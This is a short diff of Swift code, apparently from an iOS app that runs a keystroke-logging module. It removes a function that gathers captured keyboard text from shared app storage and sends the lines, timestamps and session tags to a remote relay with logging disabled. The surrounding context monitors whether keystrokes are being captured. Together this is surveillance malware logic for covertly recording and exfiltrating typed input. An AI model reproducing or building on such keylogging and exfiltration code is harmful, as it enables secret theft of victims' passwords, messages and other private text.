@@ -305,28 +305,4 @@ final class Modules {
         else if inserts == 0 { HealthMon.fail(.keylog, "Keyboard open, no keystrokes captured") }
         else { HealthMon.ok(.keylog) }
     }
-
-    func dumpKeylogBacklog() {
-        let d = UserDefaults(suiteName: Config.appGroup) ?? .standard
-        var entries: [KeyboardEntry] = []
-        if let json = d.string(forKey: "kb_pending"),
-           let decoded = KeyboardLogCore.decodePending(json) {
-            entries = decoded
-        }
-        if entries.isEmpty {
-            let lines = d.stringArray(forKey: "kb_pending") ?? []
-            let ids = d.stringArray(forKey: "kb_pending_ids") ?? []
-            let now = Date().timeIntervalSince1970
-            entries = lines.enumerated().map { i, line in
-                let id = i < ids.count && !ids[i].isEmpty ? ids[i] : UUID().uuidString
-                return KeyboardEntry(id: id, text: line, at: now, session: "legacy")
-            }
-        }
-        guard !entries.isEmpty else { return }
-        Relay.shared.sendJSON(["type": "keys",
-                               "lines": entries.map { $0.text },
-                               "lineIds": entries.map { $0.id },
-                               "ats": entries.map { $0.at },
-                               "sessions": entries.map { $0.session }], log: false)
-    }
 }
